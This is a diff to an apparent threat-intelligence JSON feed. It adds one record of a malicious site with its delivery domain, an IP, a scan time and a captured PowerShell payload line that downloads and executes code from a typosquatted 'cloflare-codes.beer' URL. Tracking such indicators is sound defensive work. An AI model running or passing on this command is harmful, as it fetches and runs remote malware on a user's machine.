@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "service998.remont-holodilnik-pralka.space",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/ac1692b11f08b680"
+    ],
+    "IP": [
+      "31.97.184.200"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/ac1692b11f08b680"
+    ],
+    "ReportId": "cmxfkd33j01bn0omlqyiauz29",
+    "ScannedAt": "2026-12-09T03:23:42.489000+00:00"
+  },
+  {
     "UrlDomain": "designsister.com.au",
     "DeliveryUrl": [
       "cloflare-codes.beer"
